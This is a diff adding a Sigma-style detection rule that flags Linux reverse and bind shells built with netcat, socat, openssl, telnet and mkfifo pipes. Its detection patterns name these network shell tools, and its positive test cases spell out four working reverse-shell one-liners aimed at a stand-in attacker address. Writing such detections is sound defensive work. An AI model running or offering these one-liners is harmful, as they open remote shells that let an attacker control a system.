@@ -1,0 +1,103 @@
+title: Linux Reverse Shell via Netcat, Socat, OpenSSL, Telnet or FIFO Pipe
+id: e7a2c519-3b64-48d1-9f05-42d8b1e63a23
+status: test
+description: >-
+  Detects Linux reverse or bind shells established with common network and
+  system utilities: nc/ncat/netcat/busybox -e/-c/--sh-exec, mkfifo named-pipe
+  relays into nc/openssl/telnet, socat EXEC/SYSTEM over TCP/OpenSSL, OpenSSL
+  s_client piped to a shell, and double-pipe telnet reverse shells.
+references:
+  - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
+  - https://gtfobins.github.io/
+author: Delta Threat Intelligence
+date: '2026-12-13'
+modified: '2026-12-13'
+tags:
+  - attack.execution
+  - attack.command_and_control
+  - attack.t1059.004
+  - attack.t1095
+logsource:
+  category: process_creation
+  product: linux
+detection:
+  selection_nc_exec_img:
+    Image|endswith:
+      - /nc
+      - /ncat
+      - /netcat
+      - /busybox
+  selection_nc_exec_cmd:
+    CommandLine|contains:
+      - ' -e /bin/'
+      - ' -e sh'
+      - ' -e bash'
+      - ' -c /bin/'
+      - ' -c sh'
+      - ' -c bash'
+      - '--sh-exec'
+      - '--lua-exec'
+  selection_mkfifo_pipe:
+    CommandLine|contains:
+      - 'mkfifo '
+      - 'mknod '
+    CommandLine|contains|all:
+      - '/bin/'
+  selection_mkfifo_net:
+    CommandLine|contains:
+      - 'nc '
+      - 'ncat '
+      - 'netcat '
+      - 'telnet '
+      - 'openssl '
+  selection_socat_shell:
+    CommandLine|contains:
+      - 'socat '
+    CommandLine|contains|all:
+      - 'exec:'
+  selection_socat_proto:
+    CommandLine|contains:
+      - 'tcp:'
+      - 'tcp4:'
+      - 'tcp6:'
+      - 'openssl:'
+      - 'udp:'
+  selection_openssl_shell:
+    CommandLine|contains:
+      - '| /bin/sh'
+      - '| /bin/bash'
+      - '| sh '
+      - '| bash '
+    CommandLine|contains|all:
+      - 'openssl'
+      - 's_client'
+      - '-connect'
+  selection_telnet_double:
+    CommandLine|contains|all:
+      - 'telnet '
+      - '/bin/'
+      - '| telnet'
+  condition: (selection_nc_exec_img and selection_nc_exec_cmd) or (selection_mkfifo_pipe and selection_mkfifo_net) or (selection_socat_shell and selection_socat_proto) or selection_openssl_shell or selection_telnet_double
+falsepositives:
+  - Rare network debugging or legacy management automation; verify immediately on production servers.
+level: critical
+x_delta:
+  direction: host
+  dc_action: alert
+  office_action: alert
+  entities: []
+  tests:
+    positive:
+      - Image: /usr/bin/ncat
+        CommandLine: 'ncat 198.51.100.10 4444 -e /bin/bash'
+      - Image: /bin/sh
+        CommandLine: 'sh -c "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 198.51.100.10 4444 >/tmp/f"'
+      - Image: /usr/bin/socat
+        CommandLine: 'socat TCP:198.51.100.10:4444 EXEC:/bin/bash,pty,stderr,setsid,sigint,sane'
+      - Image: /bin/sh
+        CommandLine: 'sh -c "openssl s_client -quiet -connect 198.51.100.10:443 | /bin/bash | openssl s_client -quiet -connect 198.51.100.10:444"'
+    negative:
+      - Image: /usr/bin/nc
+        CommandLine: 'nc -zv 10.0.0.5 443'
+      - Image: /usr/bin/openssl
+        CommandLine: 'openssl s_client -connect example.com:443 -servername example.com'
